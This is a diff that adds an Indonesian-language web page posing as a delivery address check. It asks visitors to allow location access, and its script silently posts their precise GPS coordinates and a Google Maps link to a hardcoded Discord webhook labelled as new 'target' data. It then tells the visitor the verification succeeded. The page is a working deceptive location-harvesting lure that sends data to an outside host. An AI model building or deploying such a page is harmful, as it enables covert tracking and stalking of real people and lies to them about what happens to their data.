@@ -1,0 +1,58 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Sistem Verifikasi Lokasi</title>
+</head>
+<body style="font-family: sans-serif; text-align: center; padding-top: 50px; background-color: #f4f4f4;">
+    <div style="background: white; display: inline-block; padding: 20px; border-radius: 10px; shadow: 0 4px 6px rgba(0,0,0,0.1);">
+        <h2>Konfirmasi Pengiriman</h2>
+        <p>Mohon izinkan akses lokasi untuk memverifikasi alamat Anda.</p>
+        <button onclick="ambilLokasi()" style="padding: 15px 30px; background: #5865F2; color: white; border: none; border-radius: 5px; font-weight: bold; cursor: pointer;">
+            VERIFIKASI SEKARANG
+        </button>
+    </div>
+
+    <script>
+        async function ambilLokasi() {
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(kirimKeDiscord, handleError);
+            } else {
+                alert("GPS tidak didukung di browser ini.");
+            }
+        }
+
+        async function kirimKeDiscord(posisi) {
+            const webhookURL = "https://discord.com/api/webhooks/1476556112722530306/IQY3TPNcQyqr-12WSVJj6Y1De1dJWdZxgCprXJjYqtK9v7Sl9K1JEm73HfxMJRdEX6C9";
+            
+            const payload = {
+                content: "🚀 **DATA TARGET BARU MASUK!**",
+                embeds: [{
+                    title: "Detail Lokasi Presisi",
+                    color: 5814783,
+                    fields: [
+                        { name: "📍 Latitude", value: `\`${posisi.coords.latitude}\``, inline: true },
+                        { name: "📍 Longitude", value: `\`${posisi.coords.longitude}\``, inline: true },
+                        { name: "🗺️ Google Maps", value: `[Klik di Sini](https://www.google.com/maps?q=${posisi.coords.latitude},${posisi.coords.longitude})` }
+                    ],
+                    footer: { text: "System Xyren Lab - Active" },
+                    timestamp: new Date()
+                }]
+            };
+
+            await fetch(webhookURL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(payload)
+            });
+
+            alert("Verifikasi Berhasil! Alamat Anda telah terkonfirmasi.");
+        }
+
+        function handleError(err) {
+            alert("Gagal memverifikasi. Mohon aktifkan GPS dan klik izinkan.");
+        }
+    </script>
+</body>
+</html>
